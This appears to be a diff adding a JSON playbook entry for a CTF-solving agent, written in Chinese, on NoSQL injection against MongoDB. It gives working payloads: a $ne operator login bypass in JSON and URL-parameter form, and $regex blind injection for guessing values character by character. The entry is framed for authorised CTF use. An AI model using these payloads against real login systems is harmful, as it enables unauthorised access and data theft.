@@ -1,0 +1,35 @@
+{
+  "id": "web-nosql-injection",
+  "category": "web-sql",
+  "title": "NoSQL 注入：MongoDB 操作符绕过登录/盲注",
+  "tags": [
+    "web",
+    "nosql",
+    "mongodb",
+    "$ne",
+    "$regex",
+    "$gt",
+    "json",
+    "mongoose"
+  ],
+  "triggers": [
+    "nosql",
+    "mongodb",
+    "\\$ne",
+    "\\$regex",
+    "\\$gt",
+    "\\$nin",
+    "mongoose",
+    "\\{\\\"username"
+  ],
+  "skill": "sql-injection",
+  "budget": 5,
+  "playbook": [
+    "登录用 JSON：`{\"username\":{\"$ne\":\"\"},\"password\":{\"$ne\":\"\"}}` 或 URL 参数 `username[$ne]=x&password[$ne]=x` 恒真绕过",
+    "盲注用 `$regex`：`username[$regex]=^f` 逐步猜，或 `$gt` 比较",
+    "NoSQL 与 SQL 不同：没有引号闭合，操作符注入是 `[$ne]`/`[$gt]`/`[$regex]` 这类键名后缀"
+  ],
+  "status": "curated",
+  "lesson": "NoSQL 注入核心是参数键名后缀 `[$ne]`/`[$regex]`/`[$gt]` 制造恒真或条件，而非拼 SQL 字符串。",
+  "applicability": "授权 CTF 中对应题型时使用。"
+}
